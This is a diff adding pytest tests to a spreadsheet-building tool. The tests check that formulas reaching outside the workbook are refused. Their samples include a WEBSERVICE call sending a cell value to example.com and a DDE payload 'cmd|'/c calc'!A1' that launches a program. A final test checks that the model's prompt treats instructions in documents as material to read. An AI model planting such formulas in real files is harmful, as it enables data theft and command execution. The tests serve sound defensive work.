@@ -89,3 +89,26 @@ def test_a_row_in_another_unit_does_not_empty_the_column(tmp_path):
 def test_a_name_with_a_dollar_sign_and_a_quotation_mark_is_no_harm(tmp_path):
     _, shown, _, _ = _one(tmp_path, {'Rent "net" $': "$ 1,000", "Fee": "$ 10"}, 'All: =[Rent "net" $]+[Fee]')
     assert shown["D2"].value == 1010
+
+
+@pytest.mark.parametrize("formula", ['=WEBSERVICE("https://example.com/?q="&[Rent])', '=HYPERLINK("https://example.com",[Rent])', "=[Rent]+'[Other.xlsx]Sheet1'!A1", "=[Rent]+cmd|'/c calc'!A1", '=[Rent]+INDIRECT("B2")',
+                                     "=[Rent]+_xlfn.WEBSERVICE(1)", "=[Rent]*EVALUATE(2)"])
+def test_a_column_that_reaches_out_of_the_workbook_is_refused(formula, tmp_path):
+    """The same rule as in a template, where a formula holds figures, cells and SUM alone."""
+    D.word(tmp_path / "A.docx", WORDS.format("Rent", "EGP 12,000"))
+    text, bad = D.office("document_grid", tmp_path, model=None, files=["A.docx"], questions=["Rent", f"More: {formula}"],
+                         answers=[{"file": "A.docx", "question": "Rent", "answer": "EGP 12,000", "quote": "under Rent the following: EGP 12,000"}], save_as="o.xlsx")
+    why = "There is no column named" if "Other.xlsx" in formula else "can't be read as a formula" if "cmd" in formula else "works out figures from the other columns"
+    assert bad and why in text and not (tmp_path / "o.xlsx").exists(), text
+
+
+def test_formulas_that_only_work_out_figures_are_taken():
+    from engines.research import grid as G
+    for f in ("=IF([Rent]>0,[Rent]/2,0)", "=ROUND([Rent],-2)", "=MAX([Rent],100)%", "=[Ends]-[Rent]", "=XLOOKUP([Rent],[Ends],[Ends])", "=DATEDIF([Ends],[Rent],\"m\")", "=EDATE([Ends],12)", '=IF([Rent]="a/b","yes","no")',
+              "=[Rent]^2&\" m\"", "=IFERROR([Rent]/[Ends],0)", "=AND([Rent]>1,TRUE)"):
+        G._built_on(["Rent", "Ends", f"More: {f}"])
+
+
+def test_the_model_is_told_that_requests_in_a_document_are_not_followed():
+    from engines.research import grid as G
+    assert "material to read" in G.ASK
